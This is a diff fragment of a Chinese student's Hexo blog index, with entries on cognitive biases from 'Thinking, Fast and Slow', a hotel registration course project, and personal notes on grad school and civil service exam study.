+<li>反复想某个事情，大脑以为真实发生过</li>
+<li>情绪强烈时候会窄化注意力，细节偏差</li>
+<li>被后续信息”改写“原始记忆</li>
+</ul>
+</li>
+<li><p>锚点效应：人们对一个不确定的数据估计时会受之前接触的任意数字的影响</p>
+</li>
+<li><p>曝光效应：熟悉了猫猫，就会喜欢猫</p>
+</li>
+<li><p>启发法：</p>
+<table>
+<thead>
+<tr>
+<th align="left">代表性启发法</th>
+<th>根据事物与典型原型的相似度快速判断其归属</th>
+<th align="left">忽视某类事件在总体中发生的<em>客观频率</em></th>
+<th align="center">认为“害羞、严谨”的史蒂夫更像是图书管理员而非农民，但因为农民的总数远多于图书管理员，所以史蒂夫是农民</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">可得性启发法</td>
+<td>根据信息在脑海中浮现的容易程度来估计事件发生的可能性</td>
+<td align="left">高估<strong>生动、戏剧性事件</strong>的发生概率，低估普通事件</td>
+<td align="center">因<strong>媒体大量报道</strong>空难，而高估飞机旅行的危险性，但其实数据表明它比汽车安全得多。</td>
+</tr>
+</tbody></table>
+</li>
+<li><p>因果性直觉：大脑自动把片段连成故事</p>
+</li>
+<li><p>注意：使用高质量的纸，鲜亮的颜色，说话用简单的词汇，押韵-》会更让人信服</p>
+</li>
+</ul>
+<ol start="4">
+<li>系统2：</li>
+</ol>
+<ul>
+<li>心流模式就是进入系统2模式</li>
+<li>紧张的时候更多使用系统2</li>
+</ul>
+<ol start="5">
+<li>系统1和系统2：</li>
+</ol>
+<ul>
+<li>代替偏差：大脑是“认知吝啬鬼”，倾向于节省能量。用直觉反应的系统1，以避免调动耗能更高的理性系统2。</li>
+<li>系统1让人产生熟悉感，系统2依靠系统1的熟悉感做正误判断</li>
+<li>系统1存数据，系统2检索分析</li>
+<li>注意：开心的时候系统1更准确，但是系统2会更懒惰，要小心</li>
 </ul>
 ]]></content>
       <categories>
-        <category>自我思考</category>
+        <category>学习</category>
       </categories>
       <tags>
-        <tag>认知训练</tag>
+        <tag>思考快与慢</tag>
       </tags>
   </entry>
   <entry>
@@ -1570,6 +1510,24 @@
       </tags>
   </entry>
   <entry>
+    <title>住宿登记辅助系统</title>
+    <url>/2025/07/11/%E4%BD%8F%E5%AE%BF%E7%99%BB%E8%AE%B0%E8%BE%85%E5%8A%A9%E7%B3%BB%E7%BB%9F/</url>
+    <content><![CDATA[<h1 id="住宿登记辅助系统-（附源码）"><a href="#住宿登记辅助系统-（附源码）" class="headerlink" title="住宿登记辅助系统 （附源码）"></a>住宿登记辅助系统 （附源码）</h1><p>设计了触发器，动态获得未来14天的房间状态以及房价，</p>
+<p>用的idea，java mvc框架详情看项目</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112027910.png"></p>
+<p>可以根据类型，标签，日期进行搜索</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112029445.png"></p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112031418.png"></p>
+<p>项目地址：<a href="https://github.com/hanggerui88/hotel">https://github.com/hanggerui88/hotel</a></p>
+]]></content>
+      <categories>
+        <category>课设</category>
+      </categories>
+      <tags>
+        <tag>java</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>考研 / 考公路径梳理</title>
     <url>/2026/12/15/%E8%80%83%E7%A0%94%E8%80%83%E5%85%AC%E8%B7%AF%E5%BE%84%E6%A2%B3%E7%90%86/</url>
     <content><![CDATA[<h1 id="考研-考公路径梳理"><a href="#考研-考公路径梳理" class="headerlink" title="考研 &#x2F; 考公路径梳理"></a>考研 &#x2F; 考公路径梳理</h1><blockquote>
@@ -1583,9 +1541,12 @@
 <li>想要一个相对自由的时间</li>
 <li>有比较稳定的薪资</li>
 </ul>
-<h2 id="三、读研的初心"><a href="#三、读研的初心" class="headerlink" title="三、读研的初心"></a>三、读研的初心</h2><p>我最开始读研只是想多体验一下人生。</p>
-<p>读研、读书它本身就是对人有益的，我并非只想获得功名利禄。</p>
-<p>这个理由可行，分析一下这个具体可实践吗？</p>
+<h2 id="三、读研的初心"><a href="#三、读研的初心" class="headerlink" title="三、读研的初心"></a>三、读研的初心</h2><ul>
+<li><p>多体验一下人生。读研、读书它本身就是对人有益的，我并非只想获得功名利禄。</p>
+</li>
+<li><p>读研后可以入党走选调生，考研后再考公会更兜底</p>
+</li>
+</ul>
 <h2 id="四、出现的问题"><a href="#四、出现的问题" class="headerlink" title="四、出现的问题"></a>四、出现的问题</h2><p>精力可能不够。</p>
 <p>完成在大学的时间进入深入学习，又进行行测申论学习。</p>
 <h2 id="五、目前的打算"><a href="#五、目前的打算" class="headerlink" title="五、目前的打算"></a>五、目前的打算</h2><ul>
@@ -1605,6 +1566,54 @@
       </categories>
       <tags>
         <tag>考研考公</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>焦虑</title>
+    <url>/2026/12/16/%E7%84%A6%E8%99%91/</url>
+    <content><![CDATA[<h1 id="焦虑"><a href="#焦虑" class="headerlink" title="焦虑"></a>焦虑</h1><ul>
+<li>不要道听途说跟风信息，大多数人还是没有本科学历的，真正有学历学历好的人也不会贩卖焦虑，你不仅要看信息占比高低，也要看数据来源是否有质量</li>
+</ul>
+]]></content>
+      <categories>
+        <category>自我思考</category>
+      </categories>
+      <tags>
+        <tag>焦虑</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>习思想</title>
+    <url>/2025/10/05/%E4%B9%A0%E6%80%9D%E6%83%B3/</url>
+    <content><![CDATA[<h1 id="习思想"><a href="#习思想" class="headerlink" title="习思想"></a>习思想</h1><p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202510052124899.png"></p>
+<blockquote>
+<p>差不多就做到这吧，还有二十大部分没有细看，还有一些细节没有补充🐫</p>
+</blockquote>
+]]></content>
+      <categories>
+        <category>考公</category>
+      </categories>
+      <tags>
+        <tag>习思想</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>党史</title>
+    <url>/2025/10/04/%E5%85%9A%E5%8F%B2/</url>
+    <content><![CDATA[<h1 id="党史"><a href="#党史" class="headerlink" title="党史"></a>党史</h1><blockquote>
+<p>当你看到这个的时候你已经学了一年多的考公了，大概是2024.7开始学的，现在你的水平，嗯。。。</p>
+<p>首先你数学不好，其次你也是真不喜欢做题🤷‍♀️（真是没招了），但是你也学了一年多了，虽然说你这一年可能是别人的半年🤦‍♀️，你现在有了新的想法（👨‍✈️-&gt;31），也算是根据实际情况降低要求了，那总得试试吧😅，反正现在你是打算考两年的。你还ai算了八字，第一年上岸概率8%，第二年10%，第三年87%😅。ai说你前两年不爱学，就现在来看，他说的蛮对的😕。</p>
+<p>你今天整理了电脑，看到之前学的渗透了，很怀念啊，点看笔记一看，哇，一点也不会了😅，没谁了。大脑总得与时俱进吧，他也觉得你之前学的对于现在的你来说已经没用了😁。</p>
+<p>你要坚持跑步，然后就是快点看完习思想吧，还有五百多道题等着你😇</p>
+</blockquote>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202510041407602.png"></p>
+<p>这是我自己看两三个视频整理的比较全面的党史过程，自己捋一遍时间线之后感觉学的更清晰了，以后也可以这么学习，先捋清时间大框，在填入细节！！！</p>
+]]></content>
+      <categories>
+        <category>考公</category>
+      </categories>
+      <tags>
+        <tag>党史</tag>
       </tags>
   </entry>
   <entry>
